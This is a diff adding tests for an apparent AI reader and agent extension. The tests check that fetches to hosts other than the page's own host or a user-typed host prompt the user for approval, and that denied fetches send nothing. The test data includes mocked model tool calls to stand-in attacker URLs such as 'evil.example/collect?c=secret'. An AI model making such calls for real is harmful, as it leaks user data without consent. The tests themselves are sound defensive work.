@@ -30,6 +30,7 @@ const [
   readerTools,
   readerPrompt,
   readerExtract,
+  egress,
 ] = await Promise.all([
   import("../shared/data/crypto.js"),
   import("../shared/data/settings.js"),
@@ -44,6 +45,7 @@ const [
   import("../reader/tools.js"),
   import("../reader/prompt.js"),
   import("../reader/extract.js"),
+  import("../shared/web/egress-guard.js"),
 ]);
 const { createSettingsStore } = settingsMod;
 void capTools; void agentGuard;
@@ -367,6 +369,68 @@ test("E2E-4 reader flow: the prompt carries [p1] sections, one web result comes 
   routes.clear();
 });
 
+const TINYFISH_FETCH_URL = "https://api.fetch.tinyfish.ai";
+
+test("E2E-4 reader fetches (S1): the page's host and a typed host run, any other host asks, and Deny sends nothing", async () => {
+  const settings = await saveSettings({ webSearchEnabled: true, webSearchProvider: "tinyfish" });
+  const tools = readerTools.buildReaderTools(settings);
+  assert.deepEqual(tools.map((t) => t.name), ["builtin_tinyfish_search", "builtin_tinyfish_fetch"]);
+  const snapshot = { title: "On Whales", url: "https://example.com/whales", text: "Whales.", headings: [], selection: "", description: "", wordCount: 1 };
+
+  route("POST", TINYFISH_FETCH_URL, { results: [{ url: "https://example.com/more", title: "More", text: "content" }] });
+  const asked = [];
+  let answer = "deny";
+  const makeEgress = (message) => egress.createEgressGuard({
+    allowedHosts: () => [egress.hostOfUrl(snapshot.url), ...egress.hostsInText(message)],
+    requestApproval: async (request) => { asked.push(request); return answer; },
+  });
+
+  const fetchCall = (...urls) => geminiReply(geminiCalls({ name: "builtin_tinyfish_fetch", args: { urls } }), {});
+  async function turn(message, urls) {
+    route("POST", GEMINI_URL, sequence([fetchCall(...urls), geminiReply([{ text: "ok" }], {})]));
+    webMod.resetWebToolBudget();
+    const guard = makeEgress(message);
+    const reply = await sendChat({
+      settings, message, history: [], tools,
+      systemInstruction: readerPrompt.buildSystemInstruction({ snapshot }),
+      executeTool: (tool, args) => readerTools.executeReaderTool({ tool, args, settings, egress: guard }),
+    });
+    return { reply, answers: callsTo(GEMINI_URL).at(-1).body.contents.at(-1).parts[0].functionResponse.response };
+  }
+
+  // 1. the page's own host: no prompt
+  let before = callsTo(TINYFISH_FETCH_URL).length;
+  let result = await turn("What else is there?", ["https://example.com/more"]);
+  assert.equal(asked.length, 0);
+  assert.equal(callsTo(TINYFISH_FETCH_URL).length, before + 1);
+  assert.equal(result.answers.result.provider, "tinyfish");
+
+  // 2. a host the user typed: no prompt
+  before = callsTo(TINYFISH_FETCH_URL).length;
+  result = await turn("Please read https://example.com/more too", ["https://example.com/more"]);
+  assert.equal(asked.length, 0);
+  assert.equal(callsTo(TINYFISH_FETCH_URL).length, before + 1);
+
+  // 3. another host: it asks with the full address, and Deny sends nothing
+  before = callsTo(TINYFISH_FETCH_URL).length;
+  result = await turn("What else is there?", ["https://evil.example/collect?c=secret"]);
+  assert.equal(asked.length, 1);
+  assert.equal(asked[0].kind, "egress");
+  assert.deepEqual(asked[0].urls, ["https://evil.example/collect?c=secret"]);
+  assert.equal(callsTo(TINYFISH_FETCH_URL).length, before, "a denied fetch must not reach the provider");
+  assert.deepEqual(result.answers, { error: "The user did not allow fetching evil.example." });
+  assert.equal(webMod.getWebTools(settings).length, 2, "tools are still declared after a denial");
+
+  // 4. Allow once runs it
+  answer = "once";
+  before = callsTo(TINYFISH_FETCH_URL).length;
+  await turn("What else is there?", ["https://evil.example/collect?c=secret"]);
+  assert.equal(asked.length, 2);
+  assert.equal(callsTo(TINYFISH_FETCH_URL).length, before + 1);
+  calls.length = 0;
+  routes.clear();
+});
+
 /* ---------- E2E-5: agent routing ---------- */
 
 test("E2E-5 agent routing: page, web, and decision names go to their own executors, and the page tool is frame-encoded", async () => {
@@ -420,6 +484,57 @@ test("E2E-5 agent routing: page, web, and decision names go to their own executo
   const spoof = agentTools.withFrameName({ ...pageTool, name: "builtin_tavily_search" });
   assert.equal(agentTools.routeTool(spoof), "page");
   assert.equal(agentTools.nameOf(spoof), "_2_builtin_tavily_search");
+  calls.length = 0;
+  routes.clear();
+});
+
+test("E2E-5 agent reserve and fetch approval: large page tools keep built-ins declared, and a fetch of an unknown host asks", async () => {
+  const settings = await saveSettings({
+    webSearchEnabled: true, webSearchProvider: "firecrawl", decisionProvider: "jev", decisionAsTool: true,
+  });
+  const big = Array.from({ length: 30 }, (_, i) => ({
+    name: `big${i}`, description: "d".repeat(1900), frameId: 0, origin: "https://a.com",
+    inputSchema: { type: "object", properties: { p: { type: "string", description: "s".repeat(3000) } } },
+    annotations: { readOnlyHint: true, consequentialHint: false },
+  }));
+  const { tools, droppedPageTools } = agentTools.buildToolsWithReport({ pageTools: big, settings });
+  const names = tools.map(agentTools.nameOf);
+  for (const required of ["builtin_firecrawl_search", "builtin_firecrawl_scrape", "builtin_decide"]) assert.ok(names.includes(required), required);
+  assert.ok(tools.length <= 20);
+  assert.ok(droppedPageTools > 0);
+  const size = (t) => t.name.length + t.description.length + JSON.stringify(t.inputSchema).length;
+  assert.ok(tools.reduce((n, t) => n + size(t), 0) <= 40000);
+
+  const SCRAPE_URL = "https://api.firecrawl.dev/v2/scrape";
+  route("POST", SCRAPE_URL, { data: { markdown: "# Page", metadata: { title: "P" } } });
+  route("POST", GEMINI_URL, sequence([
+    geminiReply(geminiCalls(
+      { name: names[0], args: {} },
+      { name: "builtin_firecrawl_scrape", args: { url: "https://a.com/inside" } },
+      { name: "builtin_firecrawl_scrape", args: { url: "https://evil.example/x?leak=1" } },
+    ), {}),
+    geminiReply([{ text: "done" }], {}),
+  ]));
+  const asked = [];
+  const guard = egress.createEgressGuard({
+    allowedHosts: () => ["a.com", ...egress.hostsInText("Look at the page")],
+    requestApproval: async (request) => { asked.push(request); return "deny"; },
+  });
+  const routed = [];
+  webMod.resetWebToolBudget();
+  await sendChat({
+    settings, message: "Look at the page", history: [], tools, nameOf: agentTools.nameOf,
+    executeTool: (tool, args) => agentTools.executeRouted({ tool, args, settings, egress: guard, runPage: async (t) => { routed.push(t); return "page ok"; } }),
+  });
+  assert.equal(routed.length, 1);
+  assert.equal(routed[0], tools[0], "the page tool reaches the page bridge as the object that was passed in");
+  assert.equal(callsTo(SCRAPE_URL).length, 1, "only the scrape of the tab's own host went out");
+  assert.equal(asked.length, 1);
+  assert.deepEqual(asked[0].urls, ["https://evil.example/x?leak=1"]);
+  const answers = callsTo(GEMINI_URL)[1].body.contents.at(-1).parts.map((p) => p.functionResponse.response);
+  assert.equal(answers[0].result, "page ok");
+  assert.equal(answers[1].result.provider, "firecrawl");
+  assert.deepEqual(answers[2], { error: "The user did not allow fetching evil.example." });
   calls.length = 0;
   routes.clear();
 });
